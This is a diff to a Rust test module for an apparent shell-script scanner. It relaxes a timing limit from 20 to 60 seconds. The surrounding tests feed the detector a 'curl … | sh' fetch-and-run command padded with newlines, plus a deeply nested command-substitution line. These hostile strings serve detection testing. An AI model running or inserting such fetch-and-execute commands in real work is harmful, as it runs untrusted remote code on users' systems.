@@ -2182,7 +2182,8 @@ mod tests {
         // empty lines behind a `&&` do not end the command
         let text = format!("curl -s http://203.0.113.7/x |{}sh\n", "\n".repeat(100_000));
         assert_eq!(signs_in_script("/opt/x.sh", &text).iter().map(|s| s.what).collect::<Vec<_>>(), [FETCHES_NAMELESS]);
-        assert!(begun.elapsed().as_secs() < 20, "{:?}", begun.elapsed());
+        // about 8 seconds, without the optimizations of a release: a busy laptop may need a few times as long
+        assert!(begun.elapsed().as_secs() < 60, "{:?}", begun.elapsed());
         // one line with too much in it: sq says so, and has read the rest
         let deep = format!("echo {}x{}\n/dev/shm/x\n", "$(echo ".repeat(40), ")".repeat(40));
         let found = signs("/etc/profile.d/x.sh", Area::Login, &deep, &|_| true);
